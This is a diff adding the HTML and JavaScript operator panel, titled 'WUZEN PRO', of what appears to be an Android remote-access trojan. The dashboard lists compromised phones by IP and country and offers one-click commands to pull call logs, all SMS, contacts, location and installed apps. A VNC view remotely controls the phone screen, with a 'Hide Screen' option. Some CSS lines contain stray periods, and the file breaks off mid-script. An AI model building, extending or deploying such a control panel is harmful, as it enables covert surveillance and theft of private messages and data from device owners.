@@ -1,0 +1,1257 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <title>WUZEN PRO</title>
+    <meta charset="UTF-8">
+    <link href="https://fonts.googleapis.com/css2?family=Noto+Sans+TC:wght@100..900&amp;display=swap" rel="stylesheet">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="theme-color" content="#000000">
+    <link rel="icon" href="/assets/icon.png" type="image/png">
+</head>
+
+<body>
+    <style type="text/css">
+        * {
+            font-family: "Noto Sans TC", sans-serif;
+            padding: 0;
+            margin: 0;
+            outline: 0;
+        }
+
+        body {
+            background: linear-gradient(to right, rgb(2, 46, 78), rgb(2, 26, 78), rgb(58, 2, 78), rgb(76, 3, 112));
+            background-size: 200%;
+            background-repeat: no-repeat;
+            padding-left: 10px;
+            height: 100vh;
+            animation: gradientFlow 25s ease-in-out infinite;
+            overflow: hidden;
+        }
+
+        @keyframes gradientFlow {
+            0% {
+                background-position: 0% 0%;
+            }
+
+            50% {
+                background-position: 100%;
+            }
+
+            100% {
+                background-position: 0% 0%;
+            }
+        }
+
+        .sidebar {
+            width: 60%;
+            background-color: rgba(0, 0, 0, 0.2);
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.2);
+            backdrop-filter: blur(18px);
+            color: white;
+            text-align: center;
+            height: 100vh;
+            position: fixed;
+            top: 0;
+            left: -60%;
+            transition: .5s ease;
+            z-index: 999999;
+            overflow-y: auto;
+        }
+
+        .items {
+            display: flex;
+            align-items: center;
+            height: 10px;
+            padding: 20px;
+        }
+
+        .items:hover {
+            background-color: rgba(255, 255, 255, 0.1);
+        }
+
+        .items img {
+            object-fit: contain;
+            margin-right: 10px;
+            width: 25px;
+            height: 30px;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 100%;
+            height: 30px;
+            position: relative;
+            z-index: 999;
+        }
+
+        .ic {
+            height: 80px;
+            width: 80px;
+            filter: drop-shadow(0 0 5px rgba(0, 0, 0, 0.3));
+        }
+
+        .title {
+            height: 80px;
+            width: 80px;
+            filter: drop-shadow(0 0 5px rgba(0, 0, 0, 0.3));
+            margin-left: -10px;
+        }
+
+        .active {
+            background-color: rgba(255, 255, 255, 0.1);
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+        }
+
+        .mobile {
+            justify-content: right;
+            width: calc(100% - 20px);
+            padding-right: 20px;
+            filter: drop-shadow(0 0 5px rgba(255, 255, 255, 0.3));
+            position: fixed;
+            top: 25px;
+            right: 0px;
+        }
+
+        .bar {
+            width: 50px;
+            height: 50px;
+            position: fixed;
+            top: 20px;
+            left: 20px;
+            background-color: rgba(255, 255, 255, 0.2);
+            border-radius: 50%;
+            backdrop-filter: blur(8px);
+            line-height: 50px;
+            text-align: center;
+            z-index: 9999;
+        }
+
+        .bar img {
+            width: 35px;
+            height: 30px;
+            margin-top: 13px;
+        }
+
+        ::-webkit-scrollbar {
+            display: none;
+        }
+
+        .nav {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 80px;
+            z-index: 999;
+        }
+
+        #home,
+        #vnc {
+            position: absolute;
+            top: 80px;
+            left: 0;
+            width: 100%;
+            height: calc(100vh - 80px);
+            border: none;
+        }
+
+        .alert {
+            position: relative;
+            top: 20px;
+            left: 10px;
+            width: 70%;
+            min-height: 20px;
+            height: auto;
+            border-radius: 15px;
+            background-color: rgba(200, 200, 200, 0.5);
+            backdrop-filter: blur(8px);
+            z-index: 999999999;
+            color: white;
+            padding: 15px;
+            white-space: normal;
+            word-wrap: break-word;
+            line-height: 1.5;
+            margin-top: 10px;
+            text-shadow: 0px 1px 2px rgba(0, 0, 0, 0.8);
+        }
+
+        @media (min-width: 1024px) {
+
+            #home,
+            #vnc {
+                width: 80%;
+                right: 0;
+                left: auto;
+            }
+
+            .sidebar {
+                display: block;
+                left: 0;
+                width: 20%;
+            }
+
+            .alert {
+                width: 30%;
+            }
+        }
+
+        .load {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 99999;
+            display: none;
+            justify-content: center;
+            background: rgba(255, 255, 255, 0.2);
+            align-items: center;
+        }
+
+        .loader {
+            width: 65px;
+            aspect-ratio: 1;
+            position: relative;
+        }
+
+        .loader:before,
+        .loader:after {
+            content: "";
+            position: absolute;
+            border-radius: 50px;
+            box-shadow: 0 0 0 3px inset #fff;
+            animation: l5 2.5s infinite;
+        }
+
+        .loader:after {
+            animation-delay: -1.25s;
+            border-radius: 0;
+        }
+
+        @keyframes l5 {
+            0% {
+                inset: 0 35px 35px 0
+            }
+
+            12.5% {
+                inset: 0 35px 0 0
+            }
+
+            25% {
+                inset: 35px 35px 0 0
+            }
+
+            37.5% {
+                inset: 35px 0 0 0
+            }
+
+            50% {
+                inset: 35px 0 0 35px
+            }
+
+            62.5% {
+                inset: 0 0 0 35px
+            }
+
+            75% {
+                inset: 0 0 35px 35px
+            }
+
+            87.5% {
+                inset: 0 0 35px 0
+            }
+
+            100% {
+                inset: 0 35px 35px 0
+            }
+        }
+
+
+        .homeInfo {
+            height: auto;
+            padding: 20px;
+            background-color: rgba(255, 255, 255, 0.2);
+            border-radius: 10px;
+            box-shadow: 0 0px 3px rgba(255, 255, 255, 0.2);
+            margin: 0 auto;
+            width: calc(100% - 80px);
+            color: #fafafa;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.4);
+            font-size: 18px;
+            position: relative;
+            backdrop-filter: blur(18px);
+        }
+
+        .status {
+            position: absolute;
+            top: 5px;
+            left: 20px;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding-left: 10px;
+            padding-top: 8px;
+        }
+
+        .status img {
+            width: 20px;
+            height: 20px;
+            margin-right: 3px;
+        }
+
+        .online::after {
+            content: '';
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background-color: #0dd;
+            position: absolute;
+            top: 12px;
+            left: -5px;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.2);
+        }
+
+        .offline::after {
+            content: '';
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background-color: #f05;
+            position: absolute;
+            top: 12px;
+            left: -5px;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.2);
+        }
+
+
+
+        #vnc img,
+        #videoscreen {
+            height: 300px;
+            width: 150px;
+            top: calc(50% - 150px);
+            left: calc(50% - 75px);
+            touch-action: none;
+            cursor: pointer;
+            position: fixed;
+            border: 1px solid white;
+            overflow: hidden;
+            border: 1px solid green;
+        }
+
+        #vnc #buttons {
+            display: flex;
+            position: fixed;
+            top: 150px;
+            right: 5%;
+            flex-direction: column;
+            align-items: flex-end;
+            width: 15%;
+            height: auto;
+            z-index: 9999;
+            background-color: rgba(255, 255, 255, .2);
+            border-radius: 40px;
+            backdrop-filter: blur(10px);
+        }
+
+        #vnc button {
+            height: 80px;
+            width: 100%;
+            background: transparent;
+            border: 0;
+            color: white;
+            border-radius: 30px;
+        }
+
+        #vnc button svg {
+            height: 24px;
+            width: 24px;
+        }
+
+        #vnc button:hover {
+            background-color: rgba(255, 255, 255, .2);
+        }
+
+        .options {
+            position: fixed;
+            top: 80px;
+            left: 10%;
+            z-index: 9999;
+            width: 80%;
+            display: flex;
+            height: 50px;
+            background-color: rgba(255, 255, 255, .2);
+            border-radius: 30px;
+            backdrop-filter: blur(10px);
+        }
+
+        #vnc .options button {
+            width: calc((100%)/2);
+            text-align: center;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 50px;
+        }
+
+        #vnc .options button svg {
+            margin-right: 10px;
+        }
+
+        .options button:hover {
+            background-color: rgba(255, 255, 255, .2);
+        }
+
+
+        @media (min-width: 1024px) {
+            .f {
+                display: flex;
+                align-items: flex-start;
+                justify-content: center;
+                position: relative;
+                height: 100%;
+                width: 70%;
+            }
+
+            .vcontainer,
+            .btns {
+                width: 45%;
+                position: relative;
+                height: 100%;
+            }
+
+            .btns {
+                padding-right: 20%;
+                display: flex;
+                flex-direction: column;
+                align-items: flex-end;
+            }
+
+            #videoscreen,
+            #video {
+                position: absolute;
+            }
+
+            #vnc .options,
+            #vnc #buttons {
+                position: relative;
+                display: flex;
+                flex-direction: column;
+                height: auto;
+                width: 20%;
+                backdrop-filter: none;
+                border-radius: 0 0 30px 30px.
+            }
+
+            #vnc .options {
+                height: 27%;
+                width: 40%;
+                top: 0;
+                border-radius: 30px 30px 0 30px;
+            }
+
+            #vnc #buttons {
+                height: 67%;
+                bottom: 0;
+                right: -10%;
+                top: auto.
+            }
+
+            #vnc button,
+            .options button {
+                height: calc(100%/4);
+                width: 100%;
+                margin-top: 10px;
+                background: transparent;
+                padding: 0;
+                margin: 0;
+            }
+
+            #vnc .options button {
+                height: calc(100%/2);
+                width: 100%;
+            }
+        }
+
+        /* VNC Canvas styling */
+        #vncCanvas {
+            display: block;
+            max-width: 100%;
+            max-height: 100%;
+            margin: 0 auto;
+            border: 1px solid #333;
+            background: #000;
+        }
+
+        .vnc-controls {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            z-index: 10000;
+            display: flex;
+            gap: 10px;
+            flex-wrap: wrap;
+        }
+
+        .vnc-controls button {
+            padding: 10px 20px;
+            background: rgba(255, 255, 255, 0.2);
+            border: none;
+            border-radius: 8px;
+            color: white;
+            cursor: pointer;
+            backdrop-filter: blur(10px);
+        }
+
+        .vnc-controls button:hover {
+            background: rgba(255, 255, 255, 0.3);
+        }
+
+        .device-list {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+            gap: 20px;
+            padding: 20px;
+        }
+
+        .device-card {
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 12px;
+            padding: 20px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            transition: transform 0.2s, box-shadow 0.2s;
+        }
+
+        .device-card:hover {
+            transform: translateY(-4px);
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.3);
+        }
+
+        .device-card .device-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 16px;
+        }
+
+        .device-card .device-name {
+            font-size: 18px;
+            font-weight: 600;
+            color: white;
+        }
+
+        .device-card .device-status {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 14px;
+        }
+
+        .device-card .status-dot {
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+        }
+
+        .device-card .status-dot.online {
+            background: #0dd;
+            box-shadow: 0 0 8px #0dd;
+        }
+
+        .device-card .status-dot.offline {
+            background: #f05;
+            box-shadow: 0 0 8px #f05;
+        }
+
+        .device-card .device-info {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 8px;
+            font-size: 14px;
+            color: #ddd;
+        }
+
+        .device-card .device-info .label {
+            color: #999;
+        }
+
+        .device-card .device-info .value {
+            color: #fff;
+        }
+
+        .device-card .device-actions {
+            margin-top: 16px;
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .device-card .device-actions button {
+            flex: 1;
+            min-width: 120px;
+            padding: 10px;
+            background: rgba(255, 255, 255, 0.15);
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            border-radius: 8px;
+            color: white;
+            cursor: pointer;
+            font-size: 13px;
+            transition: background 0.2s;
+        }
+
+        .device-card .device-actions button:hover {
+            background: rgba(255, 255, 255, 0.25);
+        }
+
+        .device-card .device-actions button:disabled {
+            opacity: 0.5;
+            cursor: not-allowed.
+        }
+
+        .empty-state {
+            text-align: center;
+            padding: 60px 20px;
+            color: #aaa;
+        }
+
+        .empty-state svg {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 16px;
+            opacity: 0.5;
+        }
+    </style>
+
+    <div class="load" style="display: none;">
+        <div class="loader"></div>
+    </div>
+
+    <div class="nav">
+        <div class="logo mobile">
+            <img src="/icon.png" class="ic">
+            <img src="/text.png" class="title">
+        </div>
+
+        <div class="bar">
+            <img src="/manage.png">
+        </div>
+    </div>
+
+    <div class="sidebar" style="left: 0%;">
+
+        <br><br>
+
+        <div class="logo">
+            <img src="/icon.png" class="ic">
+            <img src="/text.png" class="title">
+        </div>
+
+        <br><br>
+
+        <div class="items active" data-view="dashboard">
+
+            <img src="/home2.png"> <span>Dashboard</span>
+
+        </div>
+
+        <div class="items" data-view="devices">
+
+            <img src="/desktop.png"> <span>Devices</span>
+
+        </div>
+
+        <div class="items" data-view="vnc">
+
+            <img src="/inject.png"> <span>VNC</span>
+
+        </div>
+
+        <br><br>
+        <br><br>
+
+    </div>
+
+    <!-- Dashboard View -->
+    <div id="dashboard" class="view">
+        <div class="homeInfo">
+            <br>
+            <h2 style="color: white; text-align: center; margin-bottom: 20px;">{{.Title}}</h2>
+            {{if .Devices}}
+            <div class="device-list">
+                {{range .Devices}}
+                <div class="device-card" data-device-id="{{.UUID}}">
+                    <div class="device-header">
+                        <div class="device-name">{{.DeviceName}}</div>
+                        <div class="device-status">
+                            <span class="status-dot {{if eq .Status "online"}}online{{else}}offline{{end}}"></span>
+                            <span>{{if eq .Status "online"}}Online{{else}}Offline{{end}}</span>
+                        </div>
+                    </div>
+                    <div class="device-info">
+                        <div><span class="label">Model:</span> <span class="value">{{.Brand}} {{.Model}}</span></div>
+                        <div><span class="label">Android:</span> <span class="value">{{.OSVersion}} (SDK {{.SDKInt}})</span></div>
+                        <div><span class="label">Battery:</span> <span class="value">{{.Battery}}%</span></div>
+                        <div><span class="label">Country:</span> <span class="value">{{.Country}}</span></div>
+                        <div><span class="label">IP:</span> <span class="value">{{.IP}}</span></div>
+                        <div><span class="label">Last Seen:</span> <span class="value">{{formatTime .LastSeen}}</span></div>
+                    </div>
+                    <div class="device-actions">
+                        <button onclick="openVNC('{{.UUID}}')" {{if ne .Status "online"}}disabled{{end}}>VNC</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'call_log')" {{if ne .Status "online"}}disabled{{end}}>Call Logs</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'all_sms')" {{if ne .Status "online"}}disabled{{end}}>SMS</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'contacts')" {{if ne .Status "online"}}disabled{{end}}>Contacts</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'location')" {{if ne .Status "online"}}disabled{{end}}>Location</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'apps')" {{if ne .Status "online"}}disabled{{end}}>Apps</button>
+                    </div>
+                </div>
+                {{end}}
+            </div>
+            {{else}}
+            <div class="empty-state">
+                <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+                    <path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9" />
+                    <path d="M13.73 21a2 2 0 0 1-3.46 0" />
+                </svg>
+                <p>No devices connected</p>
+            </div>
+            {{end}}
+        </div>
+    </div>
+
+    <!-- Devices View (alias for dashboard) -->
+    <div id="devices" class="view" style="display: none;">
+        <div class="homeInfo">
+            <br>
+            <h2 style="color: white; text-align: center; margin-bottom: 20px;">Connected Devices</h2>
+            {{if .Devices}}
+            <div class="device-list">
+                {{range .Devices}}
+                <div class="device-card" data-device-id="{{.UUID}}">
+                    <div class="device-header">
+                        <div class="device-name">{{.DeviceName}}</div>
+                        <div class="device-status">
+                            <span class="status-dot {{if eq .Status "online"}}online{{else}}offline{{end}}"></span>
+                            <span>{{if eq .Status "online"}}Online{{else}}Offline{{end}}</span>
+                        </div>
+                    </div>
+                    <div class="device-info">
+                        <div><span class="label">Model:</span> <span class="value">{{.Brand}} {{.Model}}</span></div>
+                        <div><span class="label">Android:</span> <span class="value">{{.OSVersion}} (SDK {{.SDKInt}})</span></div>
+                        <div><span class="label">Battery:</span> <span class="value">{{.Battery}}%</span></div>
+                        <div><span class="label">Country:</span> <span class="value">{{.Country}}</span></div>
+                        <div><span class="label">IP:</span> <span class="value">{{.IP}}</span></div>
+                        <div><span class="label">Last Seen:</span> <span class="value">{{formatTime .LastSeen}}</span></div>
+                    </div>
+                    <div class="device-actions">
+                        <button onclick="openVNC('{{.UUID}}')" {{if ne .Status "online"}}disabled{{end}}>VNC</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'call_log')" {{if ne .Status "online"}}disabled{{end}}>Call Logs</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'all_sms')" {{if ne .Status "online"}}disabled{{end}}>SMS</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'contacts')" {{if ne .Status "online"}}disabled{{end}}>Contacts</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'location')" {{if ne .Status "online"}}disabled{{end}}>Location</button>
+                        <button onclick="sendCommand('{{.UUID}}', 'apps')" {{if ne .Status "online"}}disabled{{end}}>Apps</button>
+                    </div>
+                </div>
+                {{end}}
+            </div>
+            {{else}}
+            <div class="empty-state">
+                <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+                    <path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9" />
+                    <path d="M13.73 21a2 2 0 0 1-3.46 0" />
+                </svg>
+                <p>No devices connected</p>
+            </div>
+            {{end}}
+        </div>
+    </div>
+
+    <!-- VNC View -->
+    <div id="vnc" class="view" style="display: none;">
+        <div class="f">
+            <div class="btns">
+                <div class="options">
+
+                    <button onclick="hideSkeleton(this);">
+                        <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="currentColor" viewBox="0 0 16 16">
+                            <path d="m10.79 12.912-1.614-1.615a3.5 3.5 0 0 1-4.474-4.474l-2.06-2.06C.938 6.278 0 8 0 8s3 5.5 8 5.5a7 7 0 0 0 2.79-.588M5.21 3.088A7 7 0 0 1 8 2.5c5 0 8 5.5 8 5.5s-.939 1.721-2.641 3.238l-2.062-2.062a3.5 3.5 0 0 0-4.474-4.474z" />
+                            <path d="M5.525 7.646a2.5 2.5 0 0 0 2.829 2.829zm4.95.708-2.829-2.83a2.5 2.5 0 0 1 2.829 2.829zm3.171 6-12-12 .708-.708 12 12z" />
+                        </svg> Hide Skeleton
+                    </button>
+
+
+                    <button onclick="hideScreen(this);">
+                        <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="currentColor" viewBox="0 0 16 16">
+                            <path d="m10.79 12.912-1.614-1.615a3.5 3.5 0 0 1-4.474-4.474l-2.06-2.06C.938 6.278 0 8 0 8s3 5.5 8 5.5a7 7 0 0 0 2.79-.588M5.21 3.088A7 7 0 0 1 8 2.5c5 0 8 5.5 8 5.5s-.939 1.721-2.641 3.238l-2.062-2.062a3.5 3.5 0 0 0-4.474-4.474z" />
+                            <path d="M5.525 7.646a2.5 2.5 0 0 0 2.829 2.829zm4.95.708-2.829-2.83a2.5 2.5 0 0 1 2.829 2.829zm3.171 6-12-12 .708-.708 12 12z" />
+                        </svg> Hide Screen
+                    </button>
+
+
+                </div>
+
+
+                <div id="buttons">
+
+
+                    <button onclick="sendGlobalAction('o')"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="currentColor" viewBox="0 0 16 16">
+                            <path d="M7.5 1v7h1V1z" />
+                            <path d="M3 8.812a5 5 0 0 1 2.578-4.375l-.485-.874A6 6 0 1 0 11 3.616l-.501.865A5 5 0 1 1 3 8.812" />
+                        </svg></button>
+
+
+                    <button onclick="sendGlobalAction('r')"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="currentColor" viewBox="0 0 17 17">
+                            <path d="M11 2a3 3 0 0 1 3 3v6a3 3 0 0 1-3 3H5a3 3 0 0 1-3-3V5a3 3 0 0 1 3-3zM5 1a4 4 0 0 0-4 4v6a4 4 0 0 0 4 4h6a4 4 0 0 0 4-4V5a4 4 0 0 0-4-4z" />
+                        </svg></button>
+
+                    <button onclick="sendGlobalAction('h')"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="currentColor" viewBox="0 0 17 17">
+                            <path d="M8 15A7 7 0 1 1 8 1a7 7 0 0 1 0 14m0 1A8 8 0 1 0 8 0a8 8 0 0 0 0 16" />
+                        </svg></button>
+
+                    <button onclick="sendGlobalAction('b');"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="currentColor" viewBox="0 0 14 14">
+                            <path d="M10 12.796V3.204L4.519 8zm-.659.753-5.48-4.796a1 1 0 0 1 0-1.506l5.48-4.796A1 1 0 0 1 11 3.204v9.592a1 1 0 0 1-1.659.753" />
+                        </svg></button>
+
+
+                </div>
+            </div>
+            <br>
+
+
+            <div class="vcontainer">
+                <canvas id="vncCanvas"></canvas>
+            </div>
+
+        </div>
+
+        <div class="vnc-controls">
+            <button onclick="requestQuality('low')">Low Quality</button>
+            <button onclick="requestQuality('medium')">Medium Quality</button>
+            <button onclick="requestQuality('high')">High Quality</button>
+            <button onclick="disconnectVNC()">Disconnect</button>
+        </div>
+    </div>
+
+    <script type="text/javascript">
+        // View management
+        const views = ['dashboard', 'devices', 'vnc'];
+        let currentView = 'dashboard';
+        let currentDeviceId = null;
+        let vncClient = null;
+
+        // Initialize view switching
+        document.addEventListener('DOMContentLoaded', function() {
+            const items = document.querySelectorAll('.items[data-view]');
+            items.forEach((item, index) => {
+                item.onclick = function() {
+                    const viewName = this.getAttribute('data-view');
+                    switchView(viewName);
+
+                    items.forEach(i => i.classList.remove('active'));
+                    this.classList.add('active');
+                };
+            });
+
+            // Sidebar toggle
+            document.querySelector('.bar').addEventListener('click', function() {
+                const sidebar = document.querySelector('.sidebar');
+                if (sidebar.style.left === "0%") {
+                    sidebar.style.left = "-60%";
+                } else {
+                    sidebar.style.left = "0%";
+                }
+            });
+
+            // Close sidebar on outside click (mobile)
+            document.addEventListener("click", function(event) {
+                if (window.innerWidth > 1024) return;
+
+                if (!event.target.closest('.sidebar') && !event.target.closest('.bar')) {
+                    const sidebar = document.querySelector('.sidebar');
+                    if (sidebar.style.left === "0%") {
+                        sidebar.style.left = "-60%";
+                    }
+                }
+            });
+
+            window.addEventListener("blur", function() {
+                if (window.innerWidth > 1024) return;
+
+                const sidebar = document.querySelector(".sidebar");
+                sidebar.style.left = "-60%";
+            });
+        });
+
+        function switchView(viewName) {
+            views.forEach(v => {
+                const el = document.getElementById(v);
+                if (el) el.style.display = (v === viewName) ? 'block' : 'none';
+            });
+            currentView = viewName;
+
+            // If leaving VNC view, disconnect
+            if (viewName !== 'vnc' && vncClient) {
+                disconnectVNC();
+            }
+        }
+
+        function showAlert(msg) {
+            const alertBox = document.createElement('div');
+            alertBox.className = 'alert';
+            alertBox.textContent = msg;
+            document.body.appendChild(alertBox);
+
+            setTimeout(() => {
+                alertBox.remove();
+            }, 3000);
+        }
+
+        // VNC Functions
+        function openVNC(deviceId) {
+            currentDeviceId = deviceId;
+            switchView('vnc');
+
+            // Update sidebar active state
+            document.querySelectorAll('.items[data-view]').forEach(item => {
+                item.classList.toggle('active', item.getAttribute('data-view') === 'vnc');
+            });
+
+            // Initialize VNC client
+            if (typeof VNCClient !== 'undefined') {
+                vncClient = new VNCClient(deviceId);
+                vncClient.connect();
+            } else {
+                showAlert('VNC client not loaded');
+            }
+        }
+
+        function disconnectVNC() {
+            if (vncClient) {
+                vncClient.disconnect();
+                vncClient = null;
+            }
+            currentDeviceId = null;
+            switchView('dashboard');
+        }
+
+        function requestQuality(quality) {
+            if (vncClient) {
+                vncClient.setQuality(quality);
+            }
+        }
+
+        function sendGlobalAction(action) {
+            if (!currentDeviceId) return;
+
+            const actions = {
+                'o': 'power',
+                'r': 'reboot',
+                'h': 'home',
+                'b': 'back'
+            };
+
+            sendCommand(currentDeviceId, actions[action] || action);
+        }
+
+        function sendCommand(deviceId, command) {
+            fetch('/api/v1/dashboard/command', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    device_id: deviceId,
+                    type: command
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.success) {
+                    showAlert('Command sent: ' + command);
+                } else {
+                    showAlert('Failed: ' + (data.error || 'Unknown error'));
+                }
+            })
+            .catch(err => {
+                showAlert('Error: ' + err.message);
+            });
+        }
+
+        function hideSkeleton(btn) {
+            // Legacy function - placeholder
+            showAlert('Skeleton toggle not implemented');
+        }
+
+        function hideScreen(btn) {
+            // Legacy function - placeholder
+            showAlert('Screen toggle not implemented');
+        }
+    </script>
+
+    <!-- Embedded VNC Client Script -->
+    <script>
+        // VNC WebSocket Client
+        class VNCClient {
+            constructor(deviceId) {
+                this.deviceId = deviceId;
+                this.ws = null;
+                this.canvas = document.getElementById('vncCanvas');
+                this.ctx = this.canvas ? this.canvas.getContext('2d') : null;
+                this.quality = 'medium';
+                this.scale = 1;
+                this.frameBuffer = null;
+                this.width = 0;
+                this.height = 0;
+                this.reconnectAttempts = 0;
+                this.maxReconnectAttempts = 5;
+                this.reconnectDelay = 2000;
+            }
+
+            connect() {
+                if (!this.canvas || !this.ctx) {
+                    console.error('Canvas not found');
+                    return;
+                }
+
+                const protocol = window.location.protocol === 'https:' ? 'wss:' : 'ws:';
+                const wsUrl = `${protocol}//${window.location.host}/api/v1/agent/vnc?id=${this.deviceId}`;
+
+                console.log('Connecting to VNC WebSocket:', wsUrl);
+
+                try {
+                    this.ws = new WebSocket(wsUrl);
+                    this.ws.binaryType = 'arraybuffer';
+
+                    this.ws.onopen = () => {
+                        console.log('VNC WebSocket connected');
+                        this.reconnectAttempts = 0;
+                        this.requestFrame();
+                    };
+
+                    this.ws.onmessage = (event) => {
+                        this.handleMessage(event.data);
+                    };
+
+                    this.ws.onerror = (error) => {
+                        console.error('VNC WebSocket error:', error);
+                    };
+
+                    this.ws.onclose = () => {
+                        console.log('VNC WebSocket closed');
+                        this.attemptReconnect();
+                    };
+                } catch (err) {
+                    console.error('Failed to create WebSocket:', err);
+                    this.attemptReconnect();
+                }
+            }
+
+            disconnect() {
+                if (this.ws) {
+                    this.ws.close();
+                    this.ws = null;
+                }
+            }
+
+            attemptReconnect() {
+                if (this.reconnectAttempts < this.maxReconnectAttempts) {
+                    this.reconnectAttempts++;
+                    console.log(`Reconnecting... attempt ${this.reconnectAttempts}`);
+                    setTimeout(() => this.connect(), this.reconnectDelay * this.reconnectAttempts);
+                } else {
+                    console.error('Max reconnection attempts reached');
+                    alert('VNC connection lost. Please try again.');
+                }
+            }
+
+            handleMessage(data) {
+                if (data instanceof ArrayBuffer) {
+                    // Binary frame data - decode and render
+                    this.decodeAndRender(new Uint8Array(data));
+                } else if (typeof data === 'string') {
+                    // JSON control message
+                    try {
+                        const msg = JSON.parse(data);
+                        this.handleControlMessage(msg);
+                    } catch (e) {
+                        console.error('Failed to parse control message:', e);
+                    }
+                }
+            }
+
+            handleControlMessage(msg) {
+                switch (msg.type) {
+                    case 'init':
+                        this.width = msg.width;
+                        this.height = msg.height;
+                        this.resizeCanvas();
+                        break;
+                    case 'resize':
+                        this.width = msg.width;
+                        this.height = msg.height;
+                        this.resizeCanvas();
+                        break;
+                    case 'quality':
+                        this.quality = msg.quality;
+                        break;
+                    case 'error':
+                        console.error('VNC server error:', msg.message);
+                        alert('VNC Error: ' + msg.message);
+                        break;
+                }
+            }
+
+            decodeAndRender(uint8Array) {
+                // Expecting PNG/JPEG binary data
+                const blob = new Blob([uint8Array], { type: 'image/png' });
+                const url = URL.createObjectURL(blob);
+
+                const img = new Image();
+                img.onload = () => {
+                    this.renderFrame(img);
+                    URL.revokeObjectURL(url);
+                    this.requestFrame(); // Request next frame
+                };
+                img.onerror = () => {
+                    console.error('Failed to decode frame');
+                    URL.revokeObjectURL(url);
+                    this.requestFrame();
+                };
+                img.src = url;
+            }
+
+            renderFrame(img) {
+                if (!this.ctx || !this.canvas) return;
+
+                // Calculate scale to fit container
+                const container = this.canvas.parentElement;
+                const maxWidth = container.clientWidth - 20;
+                const maxHeight = container.clientHeight - 20;
+
+                const scaleX = maxWidth / img.width;
+                const scaleY = maxHeight / img.height;
+                this.scale = Math.min(scaleX, scaleY, 1);
+
+                // Set canvas size
+                this.canvas.width = img.width * this.scale;
+                this.canvas.height = img.height * this.scale;
+
+                // Draw frame
+                this.ctx.drawImage(img, 0, 0, this.canvas.width, this.canvas.height);
+            }
+
+            resizeCanvas() {
+                if (!this.ctx || !this.canvas) return;
+                // Canvas will be resized on next frame render
+            }
+
+            requestFrame() {
+                if (this.ws && this.ws.readyState === WebSocket.OPEN) {
+                    this.ws.send(JSON.stringify({
+                        type: 'request_frame',
+                        quality: this.quality
+                    }));
+                }
+            }
+
+            setQuality(quality) {
+                this.quality = quality;
+                if (this.ws && this.ws.readyState === WebSocket.OPEN) {
+                    this.ws.send(JSON.stringify({
+                        type: 'set_quality',
+                        quality: quality
+                    }));
+                }
+            }
+
+            // Input handling - send mouse/keyboard events
+            sendInputEvent(eventType, data) {
+                if (this.ws && this.ws.readyState === WebSocket.OPEN) {
+                    this.ws.send(JSON.stringify({
+                        type: 'input',
+                        event: eventType,
+                        data: data
+                    }));
+                }
+            }
+        }
+
+        // Initialize canvas mouse/touch handlers for VNC input
+        document.addEventListener('DOMContentLoaded', () => {
+            const canvas = document.getElementById('vncCanvas');
+            if (canvas) {
+                // Mouse events
+                canvas.addEventListener('mousedown', (e) => handleCanvasMouse(e, 'mousedown'));
+                canvas.addEventListener('mouseup', (e) => handleCanvasMouse(e, 'mouseup'));
+                canvas.addEventListener('mousemove', (e) => handleCanvasMouse(e, 'mousemove'));
+                canvas.addEventListener('wheel', (e) => handleCanvasWheel(e));
+
+                // Touch events
+                canvas.addEventListener('touchstart', (e) => handleCanvasTouch(e, 'touchstart'));
+                canvas.addEventListener('touchend', (e) => handleCanvasTouch(e, 'touchend'));
